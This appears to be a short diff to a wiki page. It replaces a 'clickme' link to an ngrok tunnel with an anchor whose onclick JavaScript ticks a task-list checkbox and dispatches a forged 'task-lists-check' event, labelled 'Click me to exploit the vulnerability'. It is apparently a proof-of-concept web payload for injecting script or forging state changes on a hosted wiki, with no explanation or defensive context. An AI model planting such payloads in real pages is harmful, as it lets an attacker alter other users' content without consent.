@@ -1,2 +1,2 @@
 Welcome to the chi wiki!
-<a href=https://d2a1-2405-201-5c2b-b043-cf5d-d07b-da69-b547.ngrok-free.app>clickme</a>
+<a href="javascript:void(0)" onclick="document.querySelector('input[class~=\"task-list-item-checkbox\"]').checked=true;document.dispatchEvent(new CustomEvent('task-lists-check', { bubbles: true, detail: { position: [0,0], checked: true } }));">Click me to exploit the vulnerability</a>
